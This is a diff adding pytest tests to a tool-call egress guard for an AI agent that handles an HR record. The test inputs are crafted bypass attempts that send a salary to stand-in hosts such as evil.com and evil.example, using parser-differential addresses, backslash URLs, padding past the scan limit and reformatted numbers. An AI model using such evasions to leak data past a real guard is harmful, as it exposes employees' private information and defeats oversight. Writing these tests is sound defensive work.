@@ -639,3 +639,94 @@ def test_internal_recipients_still_internal_end_to_end(to):
 def test_web_destination_is_read_as_written(url, destination):
     """url_host() folds the URL for matching, which must not turn a look-alike host into an internal one."""
     assert policy._destination({"_corp": []}, "web", {"url": url}, "egress") == destination
+
+
+# ------------------------------------------------------------------ parser differentials and robustness (round 3)
+
+
+@pytest.mark.parametrize(
+    "to",
+    [
+        "bob@[1.2.3.4]priya@acmeglobal.example",
+        "bob@ev_il.com<priya@acmeglobal.example>",
+        "bob@evil.com<priya@acmeglobal.example>",
+        "bob@evil.com\\priya@acmeglobal.example",
+        "priya@acmeglobal.example:bob@evil.com",
+    ],
+)
+def test_malformed_recipient_strings_are_external(to):
+    """A recipient that two mail parsers could read differently is never treated as internal."""
+    run = Run("hr")
+    run.call("get_employee_record", employee_id="E-118")
+    d = run.call("send_email", to=to, subject="info", body="salary: 182000")
+    assert d.action == "BLOCK" and "flow.restricted-egress" in d.reason, (to, d.action, d.reason)
+
+
+@pytest.mark.parametrize(
+    "url",
+    [
+        "https://evil.example\\@acmeglobal.example/x?d=182000",
+        "https://evil.example\\.acmeglobal.example/x?d=182000",
+        "https://evil.example\\acmeglobal.example/x?d=182000",
+    ],
+)
+def test_backslash_in_url_is_read_as_a_browser_does(url):
+    """urlsplit() reads 'evil.example\\@acmeglobal.example' as userinfo + an internal host; a browser sends the
+    request to evil.example."""
+    assert policy._destination({"_corp": []}, "web", {"url": url}, "egress") == "external"
+    run = Run("hr")
+    run.call("get_employee_record", employee_id="E-118")
+    d = run.call("web_fetch", url=url)
+    assert d.action == "BLOCK", (url, d.action, d.reason)
+
+
+def test_secret_past_64kb_is_still_seen():
+    for pad in (65536, 70_000, 300_000):
+        run = Run("hr")
+        run.call("get_employee_record", employee_id="E-118")
+        d = run.call("send_email", to="someone@other.example", subject="s", body="A" * pad + " salary: 182000")
+        assert d.action == "BLOCK" and "flow.restricted-egress" in d.reason, (pad, d.action, d.reason)
+
+
+def test_secret_on_a_window_boundary_is_seen():
+    from taintgate import scan
+
+    body = "A" * (scan.MAX_SCAN_BYTES - 5) + " salary: 182000 " + "B" * 10
+    run = Run("hr")
+    run.call("get_employee_record", employee_id="E-118")
+    d = run.call("send_email", to="someone@other.example", subject="s", body=body)
+    assert d.action == "BLOCK" and "flow.restricted-egress" in d.reason, (d.action, d.reason)
+
+
+def test_long_unbroken_field_is_scanned_in_linear_time():
+    import time
+
+    run = Run("hr")
+    run.call("get_employee_record", employee_id="E-118")
+    t0 = time.monotonic()
+    run.call("send_email", to="someone@acmeglobal.example", subject="s", body="a" * 65_000)
+    assert time.monotonic() - t0 < 3.0
+
+
+@pytest.mark.parametrize("digits", [310, 400, 1000])
+def test_huge_digit_run_does_not_crash_or_block(digits):
+    run = Run("hr")
+    run.call("get_employee_record", employee_id="E-118")
+    d = run.call("send_email", to="priya@acmeglobal.example", subject="s", body="ref " + "7" * digits)
+    assert d.action != "BLOCK", (digits, d.action, d.reason)
+
+
+@pytest.mark.parametrize("body", ["Order #1820001 shipped", "Prices 2018 2000 2019", "ticket 91820004 closed"])
+def test_digits_only_inside_other_numbers_are_not_the_tracked_value(body):
+    run = Run("hr")
+    run.call("get_employee_record", employee_id="E-118")
+    d = run.call("send_email", to="someone@other.example", subject="s", body=body)
+    assert "flow.restricted-egress" not in d.reason, (body, d.action, d.reason)
+
+
+@pytest.mark.parametrize("body", ["182 000", "182,000", "1 8 2 0 0 0", "182.000 EUR", "salary=182000;"])
+def test_formatted_tracked_number_is_still_caught(body):
+    run = Run("hr")
+    run.call("get_employee_record", employee_id="E-118")
+    d = run.call("send_email", to="someone@other.example", subject="s", body=body)
+    assert d.action == "BLOCK" and "flow.restricted-egress" in d.reason, (body, d.action, d.reason)
